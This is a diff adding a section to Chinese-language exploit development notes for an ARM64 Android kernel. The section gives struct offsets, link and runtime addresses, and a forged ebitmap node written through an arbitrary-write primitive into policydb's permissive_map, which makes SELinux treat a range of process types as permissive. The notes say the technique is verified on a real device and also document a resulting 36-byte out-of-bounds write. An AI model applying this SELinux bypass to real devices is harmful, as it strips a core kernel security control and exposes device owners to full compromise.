@@ -887,3 +887,28 @@ hkip_check_uid_root:
   kptr_restrict、`/proc/cmdline`、device-tree、pstore 在本设备全部被拒（附记：
   boot.img cmdline **无 `nokaslr`**，KASLR 生效）。
 - 旧脚本 `scripts/device-run.sh` 仍可用 System.map 换算五个符号生成 `/syms.txt`。
+
+## 10. A2（伪装 SELinux permissive）常量（2026-12-29，真机已验证）
+
+- `struct policydb`（size `0x1f0`=496；`pahole -C policydb build/kout-arm64/vmlinux` 与设备 kallsyms
+  `policydb 0xffffff800b9be4f8` → `policy_rwlock 0xffffff800b9be6e8` 一致）：
+  `permissive_map @ +0x1c8`（`struct ebitmap`：`node@0`、`highbit@8`、`protectable@12`，16 B；
+  `CONFIG_HKIP_SELINUX_PROT=y`），其后 `len @ +0x1d8`。
+- `struct ebitmap_node`（64 B）：`next@0`、`maps[6]@8..55`、`startbit@56`；`EBITMAP_SIZE=384`
+  （`EBITMAP_UNIT_NUMS=6`）。
+- 设备链接地址 `policydb 0xffffff800b9be4f8`；QEMU `build/System.map` `policydb 0xffffff800a94d5c8`
+  （两者 size 均 `0x1f0`，偏移一致）。
+- 读侧语义：`security_compute_av`/`_user`（`ss/services.c:1152`/`:1198`）用
+  `ebitmap_get_bit(&policydb.permissive_map, scontext->type)`（`ss/ebitmap.c:259`，先判
+  `highbit < bit`）置 `AVD_FLAGS_PERMISSIVE`；`avc_denied`（`avc.c:1007`）据此放行。
+- 本实现：伪造 node 于 `S+0x800`（`next=0`、`startbit=1098`、`maps[1]=~0`、`maps[0]=0` 留给 W1
+  附带写），W1 `gl_write(pair7, policydb+0x1c8, S+0x800)`、W2 `gl_write(pair8, policydb+0x1d0,
+  S+0x880)` ⇒ 确定性放行 type **1162..1225**；`maps[0]` 被附带写覆盖成 `&permissive_map.node`
+  ⇒ 另放行 1137..1161（bit39..63 恒 1）与随 slide 变化的低位集合。
+- 真机实测（2026-12-29）：`pdb=0xffffff9ade9be4f8`（= 链接 + slide `0x1ad3000000`）、
+  `node=0xffffffef8a8f8800`、`value=0xffffffef8a8f8880`（`highbit` = low32 = `0x8a8f8880`）。
+- **禁忌**：A2 窗口内禁止读 `/sys/fs/selinux/policy`——`ebitmap_write`（`ss/ebitmap.c:484`）按绝对
+  `rounddown(bit,64)` 分组序列化伪造 map 会多写 **36 B**（3 组 1088/1152/1216），而
+  `security_read_policy`（`services.c:3590`）只按 `policydb.len` 分配 `vmalloc_user`
+  ⇒ 越界写 36 B + `plm->len` 膨胀导致越界读 36 B（约 0.9% 跨 guard page）；写侧 `put_entry`
+  （`policydb.h:377-386`）**无边界检查**、恒返回 0。
